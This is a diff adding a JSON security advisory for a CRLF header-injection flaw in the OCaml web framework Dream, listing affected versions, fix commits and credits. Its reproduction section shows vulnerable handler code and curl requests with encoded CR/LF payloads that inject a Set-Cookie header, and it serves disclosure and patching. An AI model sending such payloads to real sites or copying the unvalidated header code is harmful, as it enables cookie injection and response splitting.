@@ -1,0 +1,121 @@
+{
+  "schema_version": "1.7.5",
+  "id": "OSEC-2026-31",
+  "modified": "2026-12-17T13:15:00Z",
+  "published": "2026-12-17T13:15:00Z",
+  "summary": "CRLF injection in response headers",
+  "details": "Dream 1.0.0 and earlier writes response header names and values to the wire\nwithout rejecting CR, LF, NUL or other control characters. Applications that\npassed untrusted input to `Dream.respond ~headers`, `Dream.response ~headers`,\n`Dream.add_header`, `Dream.set_header`, `Dream.redirect` (the `Location`\nheader) or `Dream.set_cookie ~encrypt:false` (the `Set-Cookie` header) can\ninject arbitrary headers or a response body over HTTP/1.1.\n\n## Reproduction\n\nVia a generic response-header:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  let value = Option.value ~default:\"/\" (Dream.query req \"v\") in\n  Dream.respond ~headers:[\"X-Demo\", value] \"ok\"\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?v=a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 200 OK\nX-Demo: a\nSet-Cookie: s=evil\n...\n```\n\nVia the redirect helper:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  Dream.redirect req (Option.value ~default:\"/\" (Dream.query req \"next\"))\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?next=/a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 303 See Other\nLocation: /a\nSet-Cookie: s=evil\n```\n\nVia `Dream.set_cookie ~encrypt:false`:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  let value = Option.value ~default:\"x\" (Dream.query req \"v\") in\n  let response = Dream.response \"ok\" in\n  Dream.set_cookie ~encrypt:false response req \"demo\" value;\n  Lwt.return response\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?v=a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 200 OK\nSet-Cookie: demo=a\nSet-Cookie: s=evil; Path=/; HttpOnly; SameSite=Lax\n...\n```\n\n## Timeline\n\n- 2026-12-01 Initial report of the issue\n- 2026-12-09 Merged patches into the main branch\n- 2026-12-15 Release of dream 1.0.1 and 2.0.0",
+  "severity": [
+    {
+      "type": "CVSS_V3",
+      "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+    }
+  ],
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "opam",
+        "name": "dream",
+        "purl": "pkg:opam/dream"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.0.1"
+            }
+          ]
+        }
+      ],
+      "versions": [
+        "1.0.0~alpha1",
+        "1.0.0~alpha2",
+        "1.0.0~alpha3",
+        "1.0.0~alpha4",
+        "1.0.0~alpha5",
+        "1.0.0~alpha6",
+        "1.0.0~alpha7",
+        "1.0.0~alpha8",
+        "1.0.0"
+      ],
+      "ecosystem_specific": {
+        "opam_constraint": "dream {< \"1.0.1\"}",
+        "affected_bindings": [
+          "Dream.add_header",
+          "Dream.set_header",
+          "Dream.response",
+          "Dream.respond",
+          "Dream.redirect",
+          "Dream.set_cookie"
+        ]
+      }
+    },
+    {
+      "ranges": [
+        {
+          "type": "GIT",
+          "repo": "https://github.com/camlworks/dream",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "0bcdb3d84d75a1ddf0cc3688fe8fcb03aa35cb7a"
+            }
+          ]
+        },
+        {
+          "type": "GIT",
+          "repo": "https://github.com/camlworks/dream",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "a128101388774799384aaef03346024b642561a1"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "FIX",
+      "url": "https://github.com/camlworks/dream/pull/494"
+    },
+    {
+      "type": "FIX",
+      "url": "https://github.com/camlworks/dream/pull/495"
+    },
+    {
+      "type": "FIX",
+      "url": "https://github.com/camlworks/dream/pull/497"
+    }
+  ],
+  "credits": [
+    {
+      "name": "Cuihtlauac Alvarado",
+      "type": "REPORTER"
+    },
+    {
+      "name": "Hannes Mehnert",
+      "type": "COORDINATOR"
+    },
+    {
+      "name": "Sebastian Willenbrink",
+      "type": "REMEDIATION_DEVELOPER"
+    }
+  ],
+  "database_specific": {
+    "osv": "https://github.com/ocaml/security-advisories/tree/generated-osv/2026/OSEC-2026-31.json",
+    "human_link": "https://github.com/ocaml/security-advisories/tree/main/advisories/2026/OSEC-2026-31.md",
+    "cwe": [
+      "CWE-113"
+    ]
+  }
+}
